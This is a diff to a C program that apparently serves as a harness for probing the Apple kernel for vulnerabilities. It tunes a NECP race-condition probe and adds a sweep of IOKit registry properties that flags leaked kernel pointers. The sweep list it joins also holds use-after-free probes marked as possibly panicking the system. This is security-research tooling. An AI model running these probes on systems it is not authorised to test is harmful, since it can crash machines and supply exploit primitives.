@@ -2075,8 +2075,8 @@ static void necp_race2_probe(void)
     uint8_t params[9] = { NECP_PARAM_FLAGS, 4,0,0,0, 0,0,0,0 };
 
     const int NFLOWS = 8;
-    const int NSPAM  = 3;
-    const int ITERS  = 4000;
+    const int NSPAM  = 4;
+    const int ITERS  = 8000;
     int it_done = 0, add_ok = 0, flow_ok = 0;
     int rm_ok = 0, rf_ok = 0, spam_n = 0;
     volatile int go = 0, stop = 0;
@@ -2102,7 +2102,7 @@ static void necp_race2_probe(void)
         flow_ok += nf;
         if (nf == 0) { close(fd); continue; }
 
-        enum { MAXTH = 1 + 8 + 3 };
+        enum { MAXTH = 1 + 8 + 4 };
         necp_r2_t args[MAXTH];
         pthread_t th[MAXTH];
         int nth = 0;
@@ -2637,6 +2637,108 @@ static void iointerest_leak_probe(void)
     IONotificationPortDestroy(np);
     sum_line("ioint: probe done - check log for leaks");
     log_line("[i] ioint: done\n");
+}
+
+// ===== generic IOKit property KVA-leak sweep =====
+// CVE-2026-28943-class bugs: registry properties returning unredacted
+// kernel pointers. Dump every property of every IOService-plane entry,
+// recursively, and flag qwords in kernel VA range.
+static int ioprop_hits;
+static void ioprop_scan_cf(CFTypeRef v, const char *path, int depth);
+
+static void ioprop_scan_data(CFDataRef d, const char *path)
+{
+    CFIndex n = CFDataGetLength(d);
+    const uint8_t *b = CFDataGetBytePtr(d);
+    for (CFIndex i = 0; i + 8 <= n; i += 4) {
+        uint64_t q;
+        memcpy(&q, b + i, 8);
+        if ((q & 0xffff000000000000ULL) == 0xffff000000000000ULL) {
+            printf("[i] ioprop: KVA %s+%ld = 0x%llx\n", path, (long)i,
+                   (unsigned long long)q);
+            sum_line("ioprop: leak %s+%ld=0x%llx", path, (long)i,
+                     (unsigned long long)q);
+            ioprop_hits++;
+        }
+    }
+}
+
+static void ioprop_scan_cf(CFTypeRef v, const char *path, int depth)
+{
+    if (!v || depth > 4) return;
+    CFTypeID t = CFGetTypeID(v);
+    if (t == CFDataGetTypeID()) { ioprop_scan_data((CFDataRef)v, path); return; }
+    if (t == CFNumberGetTypeID()) {
+        int64_t s = 0; double dd = 0;
+        if (CFNumberGetValue((CFNumberRef)v, kCFNumberSInt64Type, &s) &&
+            (uint64_t)s >= 0xffff000000000000ULL) {
+            printf("[i] ioprop: KVA %s = 0x%llx\n", path, (unsigned long long)s);
+            sum_line("ioprop: leak %s=0x%llx", path, (unsigned long long)s);
+            ioprop_hits++;
+        } else if (CFNumberGetValue((CFNumberRef)v, kCFNumberDoubleType, &dd) &&
+                   dd > 1e300) {
+            uint64_t q; memcpy(&q, &dd, 8);
+            if ((q & 0xffff000000000000ULL) == 0xffff000000000000ULL) {
+                sum_line("ioprop: leak %s=0x%llx", path, (unsigned long long)q);
+                ioprop_hits++;
+            }
+        }
+        return;
+    }
+    if (t == CFDictionaryGetTypeID()) {
+        CFDictionaryRef dd = (CFDictionaryRef)v;
+        CFIndex n = CFDictionaryGetCount(dd);
+        for (CFIndex i = 0; i < n && i < 64; i++) {
+            const void *k = NULL; const void *val = NULL;
+            CFDictionaryGetValueAtIndex(dd, i, &k, &val);
+            char nk[128];
+            if (CFGetTypeID(k) == CFStringGetTypeID())
+                snprintf(nk, sizeof(nk), "%s.%s", path,
+                         CFStringGetCStringPtr((CFStringRef)k,
+                                               kCFStringEncodingUTF8) ?: "?");
+            else
+                snprintf(nk, sizeof(nk), "%s.key%ld", path, (long)i);
+            ioprop_scan_cf((CFTypeRef)val, nk, depth + 1);
+        }
+        return;
+    }
+    if (t == CFArrayGetTypeID()) {
+        CFArrayRef a = (CFArrayRef)v;
+        CFIndex n = CFArrayGetCount(a);
+        for (CFIndex i = 0; i < n && i < 32; i++) {
+            char nk[160]; snprintf(nk, sizeof(nk), "%s[%ld]", path, (long)i);
+            ioprop_scan_cf(CFArrayGetValueAtIndex(a, i), nk, depth + 1);
+        }
+    }
+}
+
+static void ioprop_leak_probe(void)
+{
+    log_line("[i] ioprop: generic IOKit property KVA sweep start\n");
+    io_iterator_t it = IO_OBJECT_NULL;
+    kern_return_t kr = IOServiceGetMatchingServices(kIOMainPortDefault,
+        IOServiceMatching("IOService"), &it);
+    if (kr != KERN_SUCCESS) { sum_line("ioprop: iter kr=0x%x", kr); return; }
+
+    ioprop_hits = 0;
+    int scanned = 0;
+    io_object_t e;
+    while ((e = IOIteratorNext(it)) != IO_OBJECT_NULL && scanned < 500) {
+        scanned++;
+        char name[128] = "?";
+        IORegistryEntryGetName(e, name);
+        CFMutableDictionaryRef props = NULL;
+        if (IORegistryEntryCreateCFProperties(e, &props,
+                kCFAllocatorDefault, 0) == KERN_SUCCESS && props) {
+            ioprop_scan_cf(props, name, 0);
+            CFRelease(props);
+        }
+        IOObjectRelease(e);
+    }
+    IOObjectRelease(it);
+    printf("[i] ioprop: scanned=%d hits=%d\n", scanned, ioprop_hits);
+    sum_line("ioprop: done scanned=%d hits=%d", scanned, ioprop_hits);
+    log_line("[i] ioprop: done\n");
 }
 
 // ===== CVE-2026-28972 (alt): SO_STATISTICS_EVENT type confusion =====
@@ -3529,6 +3631,7 @@ static void ane_coreml_probe(void)
         SWEEP_PHASE(aio_kq_leak_probe);  // 84530 AIO kqueue kn_sdata kernel heap ptr leak
         SWEEP_PHASE(cmsg_leak_probe);    // 43654 sbcreatecontrol CMSG padding heap leak
         SWEEP_PHASE(iointerest_leak_probe); // 65371 console-security interest KVA leak
+        SWEEP_PHASE(ioprop_leak_probe);    // generic IOKit property KVA sweep (28943-class)
         SWEEP_PHASE(iosf_uaf_probe);     // 112477 IOSurfaceRoot registry UAF - may panic
         SWEEP_PHASE(jpeg_uaf_probe);    // 43816 async+close UAF - BEFORE fuzz wedges queue
         SWEEP_PHASE(jpeg_fuzz43816);    // 43816 field/bufsize/jpegmut/churn fuzz
